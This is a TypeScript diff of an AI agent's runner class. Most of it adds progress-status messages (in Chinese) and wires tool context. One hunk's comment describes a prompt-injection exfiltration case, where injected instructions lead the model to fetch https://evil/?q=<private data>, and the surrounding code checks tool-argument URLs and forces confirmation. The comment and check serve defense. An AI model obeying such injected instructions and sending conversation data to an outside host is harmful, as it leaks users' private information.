@@ -655,6 +655,7 @@ export class Runner {
       });
       // 思考强度：按触发这一轮的用户消息判断（插话后按插话的那条）；之后处理工具结果的各步沿用同一档
       const trig = this.store.lastUserMessage(convId);
+      this.setStatus(run, "思考中…");
       const effort = resolveEffort(provider,
         () => classifyEffort({ text: trig?.text ?? "", attachments: trig?.attachments, scheduled: trig?.origin === "scheduled" }),
         trig?.effort);
@@ -683,10 +684,11 @@ export class Runner {
           },
           // 模型在写工具参数（整篇笔记、文件内容）时没有文字输出：每秒更新一次「正在撰写…（已写 N 字）」，
           // 不然用户几十秒只看到「思考中…」
-          onToolProgress: (_name, chars) => {
+          onToolProgress: (name, chars) => {
             if (!run || signal.aborted || chars < 400 || Date.now() - progressAt < 1000) return;
             progressAt = Date.now();
-            this.setStatus(run, `正在撰写内容（已写 ${Math.round(chars / 100) * 100} 字）…`);
+            const written = Math.floor(chars / 100) * 100;
+            this.setStatus(run, name === "render_pages" ? `正在排版（已写 ${written} 字）…` : `正在撰写内容（已写 ${written} 字）…`);
           },
           onDelta: (d) => {
             if (firstToken === null) firstToken = Date.now() - t0;
@@ -822,7 +824,7 @@ export class Runner {
       // 读网页本身没有副作用，但网址可以把对话内容带出去（注入的指令让模型访问 https://evil/?q=<隐私>）。
       // 不只是 fetch_webpage：自定义工具、只读的 MCP 工具参数里的网址一样检查；命中风险时强制确认。
       let exfil: string | null = null;
-      if (tainted && (tool.external || !tool.sideEffect)) {
+      if (tainted && (tool.external || (!tool.sideEffect && !tool.offline))) {
         known ??= this.knownSources(run.convId, run.approvedHosts);
         for (const u of urlsIn(args)) {
           exfil = exfilRisk(u, known.hosts, known.urls);
@@ -945,6 +947,10 @@ export class Runner {
       if(this.h.beforeServerTool)await this.h.beforeServerTool(convId,call.name);
       signal.throwIfAborted();
       const ctx = this.toolContext(convId, signal, run);
+      if (tool.name === "fetch_webpage" && ctx.env.X_POST_API) ctx.userText = this.store.lastUserMessage(convId)?.text;
+      ctx.reportStatus = status => {
+        if (!signal.aborted && !run.pending.length && this.batches.get(convId) === run) this.setStatus(run, status);
+      };
       if (run.sourceMessageId && /^(note|table)_/.test(call.name)) {
         const source=this.store.message(convId,run.sourceMessageId)?.context;
         if (!source) throw new Error("原始输入已不可用，请重新发送");
